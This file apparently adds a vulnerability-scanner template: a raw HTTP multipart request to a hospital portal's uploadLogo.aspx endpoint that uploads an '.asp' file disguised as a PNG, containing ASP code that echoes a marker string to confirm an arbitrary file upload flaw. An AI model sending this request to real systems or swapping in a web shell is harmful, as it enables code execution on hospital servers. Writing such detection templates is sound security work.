@@ -1,0 +1,18 @@
+POST /Hosp_Portal/uploadLogo.aspx HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 326
+Content-Type: multipart/form-data; boundary=d0b7a0d40eed0e32904c8017b09eb305
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:99.0) Gecko/20100101 Firefox/99.0
+
+--d0b7a0d40eed0e32904c8017b09eb305
+Content-Disposition: form-data; name="DesignId"
+
+1
+--d0b7a0d40eed0e32904c8017b09eb305
+Content-Disposition: form-data; name="Filedata"; filename="{{username}}.asp"
+Content-Type: image/png
+
+<% Response.Write("pboyjnnrfipmplsukdeczudsefxmywe") %>
+--d0b7a0d40eed0e32904c8017b09eb305--
